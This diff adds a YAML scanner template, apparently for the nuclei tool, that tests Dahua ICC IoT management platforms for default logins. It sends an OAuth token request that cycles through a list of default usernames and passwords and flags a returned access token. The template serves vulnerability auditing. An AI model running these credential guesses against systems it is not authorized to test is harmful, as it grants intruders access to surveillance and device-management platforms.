@@ -1,0 +1,47 @@
+id: dahua-icc-default-login
+name: Dahua ICC Default Login
+author: DhiyaneshDk
+severity: high
+description: Dahua ICC Intelligent IoT Integrated Management Platform contains default credentials. An attacker can authenticate to the platform using known default username and password combinations and obtain a valid access token.
+tags:
+- dahua
+- icc
+- default-login
+- nuclei
+references:
+- https://www.dahuasecurity.com/
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /evo-apigw/evo-oauth/oauth/token HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    username={{username}}&password={{password}}&grant_type=password&client_id=web_client&client_secret=web_client&public_key='
+  attack: clusterbomb
+  payloads:
+    username:
+    - justForTest
+    - system
+    - admin
+    password:
+    - '123456'
+    - admin
+    - '12345'
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"success":'
+    - '"access_token":'
+    - '"token_type":'
+  - type: status
+    status:
+    - 200
